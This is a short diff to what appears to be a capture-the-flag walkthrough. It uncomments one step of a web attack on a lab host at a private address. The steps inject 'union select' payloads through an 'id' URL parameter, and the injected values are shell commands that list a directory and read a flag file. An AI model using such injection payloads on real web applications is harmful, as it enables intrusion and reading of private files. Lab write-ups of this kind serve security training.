@@ -19,7 +19,7 @@
 ```bash
 #Open http://192.168.100.160/ in the browser
 #First, list files in the current directory using the URL parameter:
-# ?id=123 union select 'ls','ls','ls','ls'-- x
+?id=123 union select 'ls','ls','ls','ls'-- x
 #Find flag3_1gafx.txt in the displayed list
 #Then read the flag using:
 # ?id=123 union select 'id','id','cat flag3_1gafx.txt','id'
